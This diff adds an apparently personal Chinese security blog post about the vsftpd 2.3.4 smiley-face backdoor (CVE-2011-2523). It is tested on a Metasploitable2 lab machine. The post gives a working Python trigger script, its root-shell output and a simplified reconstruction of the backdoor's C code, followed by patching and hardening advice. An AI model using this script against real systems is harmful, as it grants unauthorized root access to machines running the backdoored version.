@@ -1,0 +1,399 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-root="../" data-theme="dark" data-theme-mode="auto">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>笑脸漏洞：vsftpd 2.3.4 里那个真的后门 | PHANTOM 怪盗日志</title>
+<meta name="description" content="用户名里带一个笑脸就能拿到 root，听起来像段子，但这是 2011 年真实发生过的事。Metasploitable2 里正好留着这个版本，我把检测脚本和拿 shell 的过程都跑了一遍。">
+<meta name="author" content="Phantom">
+<meta name="color-scheme" content="dark light">
+<meta name="theme-color" content="#0B0B0D" media="(prefers-color-scheme: dark)">
+<meta name="theme-color" content="#F1F0EC" media="(prefers-color-scheme: light)">
+<link rel="canonical" href="https://phantom726.github.io/posts/2026-11-29-vsftpd-smiley.html">
+
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="PHANTOM 怪盗日志">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:title" content="笑脸漏洞：vsftpd 2.3.4 里那个真的后门 | PHANTOM 怪盗日志">
+<meta property="og:description" content="用户名里带一个笑脸就能拿到 root，听起来像段子，但这是 2011 年真实发生过的事。Metasploitable2 里正好留着这个版本，我把检测脚本和拿 shell 的过程都跑了一遍。">
+<meta property="og:url" content="https://phantom726.github.io/posts/2026-11-29-vsftpd-smiley.html">
+<meta property="og:image" content="https://phantom726.github.io/assets/img/og.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="PHANTOM 怪盗日志">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="笑脸漏洞：vsftpd 2.3.4 里那个真的后门 | PHANTOM 怪盗日志">
+<meta name="twitter:description" content="用户名里带一个笑脸就能拿到 root，听起来像段子，但这是 2011 年真实发生过的事。Metasploitable2 里正好留着这个版本，我把检测脚本和拿 shell 的过程都跑了一遍。">
+<meta name="twitter:image" content="https://phantom726.github.io/assets/img/og.png">
+<meta property="article:published_time" content="2026-11-29T00:00:00+08:00">
+<meta property="article:modified_time" content="2026-11-29T00:00:00+08:00">
+<meta property="article:section" content="渗透测试">
+<meta property="article:tag" content="vsftpd">
+<meta property="article:tag" content="后门">
+<meta property="article:tag" content="CVE-2011-2523">
+<meta property="article:tag" content="Metasploitable2">
+
+<link rel="icon" href="../favicon.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="../assets/img/icon-192.png">
+<link rel="manifest" href="../manifest.webmanifest">
+<link rel="alternate" type="application/rss+xml" title="PHANTOM 怪盗日志" href="../feed.xml">
+<link rel="alternate" type="application/feed+json" title="PHANTOM 怪盗日志" href="../feed.json">
+<link rel="preload" href="../assets/fonts/anton-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../assets/css/p5r.css">
+<script>
+/* 首屏状态：在样式生效前定好主题/字号/动效，避免闪一下。
+   注意：预渲染（Speculation Rules）时 storage 可能不可用，全部包在 try 里。 */
+(function(){var h=document.documentElement;try{
+  if(document.prerendering)h.classList.add('skip-loader');
+  if(sessionStorage.getItem('p5-loaded'))h.classList.add('skip-loader');
+  if(sessionStorage.getItem('p5-wipe')==='out')h.classList.add('wipe-on');
+  var t=localStorage.getItem('p5-theme')||'auto';
+  var light=window.matchMedia('(prefers-color-scheme: light)').matches;
+  h.setAttribute('data-theme', t==='auto' ? (light?'paper':'dark') : t);
+  h.setAttribute('data-theme-mode', t);
+  var fs=localStorage.getItem('p5-fs'); if(fs)h.style.setProperty('--fs-scale', fs);
+  if(localStorage.getItem('p5-motion')==='0')h.setAttribute('data-motion','off');
+}catch(e){}})();
+</script>
+<script type="speculationrules">
+{
+  "prefetch": [
+    {
+      "where": {
+        "and": [
+          { "href_matches": "/*" },
+          { "not": { "href_matches": "/*\\?*" } },
+          { "not": { "selector_matches": "a[target=_blank]" } },
+          { "not": { "selector_matches": "[rel~=nofollow]" } }
+        ]
+      },
+      "eagerness": "moderate"
+    }
+  ]
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@graph": [
+    {
+      "@type": "BlogPosting",
+      "@id": "https://phantom726.github.io/posts/2026-11-29-vsftpd-smiley.html#post",
+      "headline": "笑脸漏洞：vsftpd 2.3.4 里那个真的后门",
+      "name": "笑脸漏洞：vsftpd 2.3.4 里那个真的后门",
+      "description": "用户名里带一个笑脸就能拿到 root，听起来像段子，但这是 2011 年真实发生过的事。Metasploitable2 里正好留着这个版本，我把检测脚本和拿 shell 的过程都跑了一遍。",
+      "inLanguage": "zh-CN",
+      "datePublished": "2026-11-29",
+      "dateModified": "2026-11-29",
+      "url": "https://phantom726.github.io/posts/2026-11-29-vsftpd-smiley.html",
+      "mainEntityOfPage": {
+        "@type": "WebPage",
+        "@id": "https://phantom726.github.io/posts/2026-11-29-vsftpd-smiley.html"
+      },
+      "author": {
+        "@type": "Person",
+        "name": "Phantom",
+        "url": "https://phantom726.github.io/"
+      },
+      "publisher": {
+        "@type": "Person",
+        "name": "Phantom"
+      },
+      "articleSection": "渗透测试",
+      "keywords": "vsftpd, 后门, CVE-2011-2523, Metasploitable2",
+      "wordCount": 707,
+      "timeRequired": "PT2M",
+      "image": "https://phantom726.github.io/assets/img/og.png"
+    },
+    {
+      "@type": "BreadcrumbList",
+      "itemListElement": [
+        {
+          "@type": "ListItem",
+          "position": 1,
+          "name": "首页",
+          "item": "https://phantom726.github.io/"
+        },
+        {
+          "@type": "ListItem",
+          "position": 2,
+          "name": "学习日志",
+          "item": "https://phantom726.github.io/archive.html"
+        },
+        {
+          "@type": "ListItem",
+          "position": 3,
+          "name": "笑脸漏洞：vsftpd 2.3.4 里那个真的后门",
+          "item": "https://phantom726.github.io/posts/2026-11-29-vsftpd-smiley.html"
+        }
+      ]
+    }
+  ]
+}
+</script>
+</head>
+<body data-page="post">
+
+<a class="skip" href="#main">跳到正文</a>
+
+<div class="grain" aria-hidden="true"></div>
+<div class="vignette" aria-hidden="true"></div>
+
+<header class="nav" id="nav">
+  <a class="nav__brand" href="../index.html">
+    <span class="nav__mark" aria-hidden="true">P</span>
+    <span class="nav__name">PHANTOM<em>怪盗日志 · TAKE YOUR HEART</em></span>
+  </a>
+  <nav class="nav__menu" id="navMenu" aria-label="主导航">
+    <a href="../index.html">首页<span>HOME</span></a>
+    <a href="../archive.html">学习日志<span>LOGBOOK</span></a>
+    <a href="../tags.html">标签<span>TAGS</span></a>
+    <a href="../about.html">关于<span>ABOUT</span></a>
+  </nav>
+  <div class="nav__side">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索文章（快捷键 /）" title="搜索　／">
+      <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="M20.5 20.5l-4.6-4.6" stroke-linecap="round"/></svg>
+    </button>
+    <button class="icon-btn icon-btn--text" id="settingsBtn" type="button"
+            popovertarget="settings" aria-label="阅读与外观设置" title="阅读与外观">
+      <span aria-hidden="true">Aa</span>
+    </button>
+    <button class="icon-btn nav__burger" id="burger" type="button" aria-label="展开菜单" aria-expanded="false" aria-controls="navMenu">
+      <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" aria-hidden="true"><path d="M3 6h18M3 12h18M3 18h18"/></svg>
+    </button>
+  </div>
+</header>
+
+<main id="main">
+<div class="progress" aria-hidden="true"><div class="progress__bar" id="progressBar"></div></div>
+  <!-- 文章页骨架。外壳（导航 / 页脚 / 面板 / 脚本）在 tools/shell.tpl.html -->
+  <article class="post" data-read="fresh">
+    <header class="post-hero">
+      <div class="wrap post-hero__inner">
+        <nav class="crumb" aria-label="面包屑">
+          <a href="../index.html">首页</a><i>/</i>
+          <a href="../archive.html">学习日志</a><i>/</i>
+          <span>渗透测试</span>
+        </nav>
+        <h1 class="post-title">笑脸漏洞：vsftpd 2.3.4 里那个真的后门</h1>
+        <div class="post-meta">
+          <time datetime="2026-11-29">DATE&nbsp;<b>2026-11-29</b></time>
+          
+          <span>707 字 · 约 2 分钟读完</span>
+          <span>FILE&nbsp;<b>2026-11-29-vsftpd-smiley.md</b></span>
+        </div>
+      </div>
+    </header>
+
+    <div class="wrap post-body">
+      <div class="prose"><p>第一次听说这个漏洞的时候我以为是梗：FTP 用户名里带个 <code>:)</code>，服务端就会在 6200 端口给你开一个 root shell。</p>
+<p>查了才发现是真的，CVE-2011-2523。2011 年 vsftpd 2.3.4 的源码包被人替换过，里面塞了一段代码，判断用户名里有没有 <code>:)</code>，有就在 6200 端口 <code>exec</code> 一个 shell。</p>
+<h2 id="一靶机环境">一、靶机环境<a class="h-anchor" href="#一靶机环境" aria-label="复制这一节的链接" data-anchor="一靶机环境"></a></h2>
+<p>Metasploitable2，地址 <code>192.168.110.129</code>，上面跑的就是 vsftpd 2.3.4。先看 banner：</p>
+<div class="code" data-lang="CODE" data-lines="1">
+<div class="code__bar"><span class="code__lang">CODE</span><span class="code__lines">1 行</span></div>
+<pre><code class="hljs"><span class="hljs-attribute">220</span> (vsFTPd <span class="hljs-number">2</span>.<span class="hljs-number">3</span>.<span class="hljs-number">4</span>)</code></pre></div>
+<p>版本号直接写在 banner 上，这类「服务主动报版本」的习惯，对防守方来说等于把弱点贴门口。</p>
+<h2 id="二检测脚本">二、检测脚本<a class="h-anchor" href="#二检测脚本" aria-label="复制这一节的链接" data-anchor="二检测脚本"></a></h2>
+<div class="code" data-lang="PYTHON" data-lines="19">
+<div class="code__bar"><span class="code__lang">PYTHON</span><span class="code__lines">19 行</span></div>
+<pre><code class="hljs language-python"><span class="hljs-keyword">import</span> socket, sys, time
+
+HOST = sys.argv[<span class="hljs-number">1</span>]
+
+s = socket.create_connection((HOST, <span class="hljs-number">21</span>), timeout=<span class="hljs-number">5</span>)
+banner = s.recv(<span class="hljs-number">1024</span>).decode(<span class="hljs-string">&#x27;utf-8&#x27;</span>, <span class="hljs-string">&#x27;ignore&#x27;</span>).strip()
+<span class="hljs-built_in">print</span>(<span class="hljs-string">&#x27;banner:&#x27;</span>, banner)
+<span class="hljs-keyword">if</span> <span class="hljs-string">&#x27;vsftpd 2.3.4&#x27;</span> <span class="hljs-keyword">not</span> <span class="hljs-keyword">in</span> banner.lower():
+    sys.exit(<span class="hljs-string">&#x27;不是这个版本&#x27;</span>)
+
+s.sendall(<span class="hljs-string">b&#x27;USER test:)\r\n&#x27;</span>)     <span class="hljs-comment"># 笑脸就在这里</span>
+time.sleep(<span class="hljs-number">0.5</span>)
+s.sendall(<span class="hljs-string">b&#x27;PASS test\r\n&#x27;</span>)
+time.sleep(<span class="hljs-number">2</span>)
+
+shell = socket.create_connection((HOST, <span class="hljs-number">6200</span>), timeout=<span class="hljs-number">5</span>)
+shell.sendall(<span class="hljs-string">b&#x27;id\n&#x27;</span>)
+time.sleep(<span class="hljs-number">0.6</span>)
+<span class="hljs-built_in">print</span>(shell.recv(<span class="hljs-number">4096</span>).decode(<span class="hljs-string">&#x27;utf-8&#x27;</span>, <span class="hljs-string">&#x27;ignore&#x27;</span>))</code></pre></div>
+<p>逻辑只有四步：读 banner 认版本、发带笑脸的用户名、等两秒、连 6200。</p>
+<h2 id="三跑出来的结果">三、跑出来的结果<a class="h-anchor" href="#三跑出来的结果" aria-label="复制这一节的链接" data-anchor="三跑出来的结果"></a></h2>
+<div class="code" data-lang="CODE" data-lines="11">
+<div class="code__bar"><span class="code__lang">CODE</span><span class="code__lines">11 行</span></div>
+<pre><code class="hljs">[<span class="hljs-number">1</span>] <span class="hljs-string">连接</span> <span class="hljs-number">192.168</span><span class="hljs-number">.110</span><span class="hljs-number">.129</span><span class="hljs-string">:21</span>
+    <span class="hljs-attr">banner:</span> <span class="hljs-number">220</span> <span class="hljs-string">(vsFTPd</span> <span class="hljs-number">2.3</span><span class="hljs-number">.4</span><span class="hljs-string">)</span>
+[<span class="hljs-number">2</span>] <span class="hljs-string">发送带笑脸的用户名触发后门</span>
+    <span class="hljs-string">&lt;-</span> <span class="hljs-string">USER</span> <span class="hljs-string">test:)</span>  <span class="hljs-string">-&gt;</span>  <span class="hljs-number">331</span> <span class="hljs-string">Please</span> <span class="hljs-string">specify</span> <span class="hljs-string">the</span> <span class="hljs-string">password.</span>
+    <span class="hljs-string">&lt;-</span> <span class="hljs-string">PASS</span> <span class="hljs-string">test</span>    <span class="hljs-string">-&gt;</span>  <span class="hljs-attr">500 OOPS:</span> <span class="hljs-string">priv_sock_get_result</span>
+[<span class="hljs-number">3</span>] <span class="hljs-string">等</span> <span class="hljs-number">2</span> <span class="hljs-string">秒后连</span> <span class="hljs-number">6200</span><span class="hljs-string">（后门端口由</span> <span class="hljs-string">vsftpd</span> <span class="hljs-string">自己开）</span>
+[<span class="hljs-number">4</span>] <span class="hljs-number">6200</span> <span class="hljs-string">已通，执行命令</span>
+    <span class="hljs-string">$</span> <span class="hljs-string">uid=0(root)</span> <span class="hljs-string">gid=0(root)</span>
+    <span class="hljs-string">$</span> <span class="hljs-string">root</span>
+    <span class="hljs-string">$</span> <span class="hljs-string">Linux</span> <span class="hljs-string">metasploitable</span> <span class="hljs-number">2.6</span><span class="hljs-number">.24</span><span class="hljs-number">-16</span><span class="hljs-string">-server</span> <span class="hljs-comment">#1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux</span>
+[<span class="hljs-string">+</span>] <span class="hljs-string">完成：这个版本的后门可以把匿名用户直接变成</span> <span class="hljs-string">root</span></code></pre></div>
+<p>三个细节值得记：</p>
+<p><strong>第一，<code>500 OOPS: priv_sock_get_result</code> 是正常现象。</strong> 这个报错恰恰说明后门被触发了——父子进程之间那条私有通信管道被 <code>exec</code> 出来的 shell 打断了，21 端口的会话就这么废掉，但 6200 已经开好。</p>
+<p><strong>第二，不需要任何凭据。</strong> 用户名随便填，密码随便填，只要用户名里带 <code>:)</code>。所以它不是「弱口令」问题，是「服务端本身有鬼」。</p>
+<p><strong>第三，拿到的是 root，不是 ftp 用户。</strong> <code>uid=0</code> 直接说明 vsftpd 是以 root 身份跑的，后门继承了这个身份，等于一步登顶。</p>
+<h2 id="四成因">四、成因<a class="h-anchor" href="#四成因" aria-label="复制这一节的链接" data-anchor="四成因"></a></h2>
+<p>官方发布的 vsftpd 2.3.4 tar 包被第三方下载站替换过，解压出来的源码里多了这么一段（还原后的逻辑）：</p>
+<div class="code" data-lang="C" data-lines="4">
+<div class="code__bar"><span class="code__lang">C</span><span class="code__lines">4 行</span></div>
+<pre><code class="hljs language-c"><span class="hljs-keyword">if</span> (<span class="hljs-built_in">strstr</span>(pass, <span class="hljs-string">&quot;:)&quot;</span>) || <span class="hljs-built_in">strstr</span>(user, <span class="hljs-string">&quot;:)&quot;</span>)) {
+    <span class="hljs-comment">/* 后门：在 6200 端口起一个 shell */</span>
+    system(<span class="hljs-string">&quot;/bin/sh -i &amp;&quot;</span>);
+}</code></pre></div>
+<p>对比 2.3.5 的源码，这段是凭空多出来的。所以这个漏洞和配置无关，任何「源码本身被动过」的东西都不在配置检查的射程内。</p>
+<h2 id="五怎么修">五、怎么修<a class="h-anchor" href="#五怎么修" aria-label="复制这一节的链接" data-anchor="五怎么修"></a></h2>
+<p>对使用者来说只有一条：<strong>升级到 2.3.5 以上</strong>，并且从官方站点下载、核对哈希。</p>
+<div class="code" data-lang="BASH" data-lines="2">
+<div class="code__bar"><span class="code__lang">BASH</span><span class="code__lines">2 行</span></div>
+<pre><code class="hljs language-bash"><span class="hljs-comment"># 官方包带签名，装之前先验</span>
+gpg --verify vsftpd-3.0.5.tar.gz.asc vsftpd-3.0.5.tar.gz</code></pre></div>
+<p>对防守方，还有几条能兜底的：</p>
+<div class="table-wrap"><table><thead><tr>
+<th>措施</th>
+<th>挡住什么</th>
+</tr>
+</thead><tbody><tr>
+<td>出网/入网只开必要端口</td>
+<td>6200 这种意外监听直接被防火墙掐掉</td>
+</tr>
+<tr>
+<td>vsftpd 用非 root 低权限账号跑</td>
+<td>后门即使开了也只是普通用户</td>
+</tr>
+<tr>
+<td>定期的端口基线比对</td>
+<td>21 之外突然多出 6200，一眼能看出异常</td>
+</tr>
+<tr>
+<td>源码/二进制哈希入库</td>
+<td>包被动过手脚能查出来</td>
+</tr>
+</tbody></table></div>
+<h2 id="六这件事真正教给我的">六、这件事真正教给我的<a class="h-anchor" href="#六这件事真正教给我的" aria-label="复制这一节的链接" data-anchor="六这件事真正教给我的"></a></h2>
+<p>以前我理解的漏洞是「代码写错了」，这个例子是「代码被人改过」。两者的检测手段完全不同：前者靠代码审计，后者靠完整性校验。</p>
+<p>所以现在装任何从第三方镜像下来的东西，我都会多看一眼哈希。Metasploitable2 里保留这个版本，就是为了让人亲手试一次——知道一个笑脸能换 root 之后，你对「下载站」这三个字的容忍度会低很多。</p>
+</div>
+      <aside class="toc" id="toc" aria-label="文章目录"><div class="toc__bar"><span>CONTENTS</span><i id="tocPct">0%</i></div><div class="toc__track"><div class="toc__fill" id="tocFill"></div></div><ul class="toc__list"><li class="lv2"><a href="#一靶机环境" data-t="一靶机环境">一、靶机环境</a></li><li class="lv2"><a href="#二检测脚本" data-t="二检测脚本">二、检测脚本</a></li><li class="lv2"><a href="#三跑出来的结果" data-t="三跑出来的结果">三、跑出来的结果</a></li><li class="lv2"><a href="#四成因" data-t="四成因">四、成因</a></li><li class="lv2"><a href="#五怎么修" data-t="五怎么修">五、怎么修</a></li><li class="lv2"><a href="#六这件事真正教给我的" data-t="六这件事真正教给我的">六、这件事真正教给我的</a></li></ul></aside>
+    </div>
+  </article>
+
+  <div class="wrap">
+    <div class="post-foot">
+      <div class="post-foot__tags"><span class="tag"><span>#vsftpd</span></span><span class="tag"><span>#后门</span></span><span class="tag"><span>#CVE-2011-2523</span></span><span class="tag"><span>#Metasploitable2</span></span></div>
+      <nav class="pager" aria-label="上下篇"><span class="pager__box is-prev is-empty"><span class="pager__dir">← NEWER</span><span class="pager__t">— 没有了 —</span></span><a class="is-next" href="2026-11-28-zoomeye-recon.html"><span class="pager__dir">OLDER →</span><span class="pager__t">ZoomEye 和子域名收集：先有一张资产地图，再谈打哪</span></a></nav>
+    </div>
+  </div>
+
+  <section class="related"><div class="wrap"><h2 class="related__t">RELATED <i>相关阅读</i></h2><div class="related__grid"><a class="related__item" href="2026-11-28-zoomeye-recon.html"><span class="related__cat">渗透测试</span><span class="related__title">ZoomEye 和子域名收集：先有一张资产地图，再谈打哪</span><span class="related__meta">2026.11.28 · 3 min</span></a><a class="related__item" href="2026-11-27-curl-basics.html"><span class="related__cat">渗透测试</span><span class="related__title">curl 常用姿势：我平时真会敲的那几条</span><span class="related__meta">2026.11.27 · 1 min</span></a><a class="related__item" href="2026-11-26-webshell-antsword.html"><span class="related__cat">渗透测试</span><span class="related__title">一句话木马和蚁剑：拿到上传点之后怎么把权限稳住</span><span class="related__meta">2026.11.26 · 2 min</span></a></div></div></section>
+
+</main>
+
+<footer class="foot">
+  <div class="wrap foot__inner">
+    <div class="foot__big">PHANTOM<br>THIEF LOG</div>
+    <div class="foot__links">
+      <a href="../index.html">首页</a>
+      <a href="../archive.html">学习日志</a>
+      <a href="../tags.html">标签</a>
+      <a href="../about.html">关于</a>
+      <a href="../feed.xml">RSS</a>
+      <a href="https://github.com/phantom726" target="_blank" rel="noopener">GitHub</a>
+    </div>
+    <div class="foot__copy">
+      <span>© 2026 <b>PHANTOM</b> · TAKE YOUR HEART</span>
+      <span><a href="../sitemap.xml">SITEMAP</a> · <a href="../feed.json">JSON FEED</a></span>
+    </div>
+  </div>
+</footer>
+
+<button class="to-top" id="toTop" type="button" aria-label="返回顶部"><span>TOP</span></button>
+
+<!-- ============ 阅读与外观（原生 Popover） ============ -->
+<div class="panel" id="settings" popover>
+  <div class="panel__hd">READING SETUP<em>阅读与外观</em></div>
+
+  <div class="panel__row">
+    <span class="panel__lb">外观</span>
+    <div class="seg" role="group" aria-label="外观模式">
+      <button type="button" data-theme-opt="auto">跟随系统</button>
+      <button type="button" data-theme-opt="dark">深色</button>
+      <button type="button" data-theme-opt="paper">纸白</button>
+    </div>
+  </div>
+
+  <div class="panel__row">
+    <span class="panel__lb">正文字号</span>
+    <div class="seg">
+      <button type="button" data-fs="-1" aria-label="缩小字号">A−</button>
+      <button type="button" data-fs="0" aria-label="恢复默认字号">100%</button>
+      <button type="button" data-fs="1" aria-label="放大字号">A+</button>
+    </div>
+  </div>
+
+  <div class="panel__row">
+    <span class="panel__lb">动效</span>
+    <div class="seg">
+      <button type="button" data-motion-opt="on">全开</button>
+      <button type="button" data-motion-opt="off">减少</button>
+    </div>
+  </div>
+
+  <div class="panel__row">
+    <span class="panel__lb">界面音效</span>
+    <div class="seg">
+      <button type="button" data-sfx-opt="off">关</button>
+      <button type="button" data-sfx-opt="on">开</button>
+    </div>
+  </div>
+
+  <p class="panel__tip">设置存在本机浏览器里，不会上传。按 <kbd>Esc</kbd> 关闭。</p>
+</div>
+
+<!-- ============ 命令面板（原生 dialog，自带焦点管理） ============ -->
+<dialog class="palette" id="palette" aria-label="搜索与快捷命令">
+  <div class="palette__box">
+    <div class="palette__hd">
+      <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" aria-hidden="true"><circle cx="11" cy="11" r="7"/><path d="M20.5 20.5l-4.6-4.6" stroke-linecap="round"/></svg>
+      <input id="paletteInput" type="text" placeholder="搜索文章，或输入命令…"
+             autocomplete="off" autocorrect="off" spellcheck="false"
+             role="combobox" aria-expanded="true" aria-controls="paletteList" aria-autocomplete="list">
+      <span class="palette__kbd">ESC</span>
+    </div>
+    <ul class="palette__list" id="paletteList" role="listbox" aria-label="结果"></ul>
+    <div class="palette__ft">
+      <span><kbd>↑</kbd><kbd>↓</kbd> 选择</span>
+      <span><kbd>↵</kbd> 打开</span>
+      <span><kbd>/</kbd> 唤起</span>
+      <span id="paletteCount"></span>
+    </div>
+  </div>
+</dialog>
+<p class="sr-only" id="live" aria-live="polite"></p>
+
+<!-- 转场擦除：仅在不支持原生 View Transitions 的浏览器里启用 -->
+<div class="wipe" id="wipe" aria-hidden="true">
+  <div class="wipe__p"></div><div class="wipe__p"></div><div class="wipe__p"></div><div class="wipe__p"></div><div class="wipe__p"></div>
+  <div class="wipe__stamp"><span>PHANTOM</span></div>
+</div>
+
+<div class="loader" id="loader">
+  <div class="loader__inner">
+    <div class="loader__bar"><div class="loader__fill"></div></div>
+    <div class="loader__t">NOW <i>LOADING</i></div>
+    <div class="loader__s">PHANTOM THIEF LOG</div>
+  </div>
+</div>
+<noscript><style>
+  .loader{display:none!important}
+  .reveal,.pop,.p5-menu__item,.card-hero{opacity:1!important;transform:none!important}
+  .palette,.panel{display:none!important}
+</style></noscript>
+
+<script src="../assets/js/config.js" defer></script>
+<script src="../assets/js/posts-data.js" defer></script>
+<script src="../assets/js/site.js" defer></script>
+</body>
+</html>
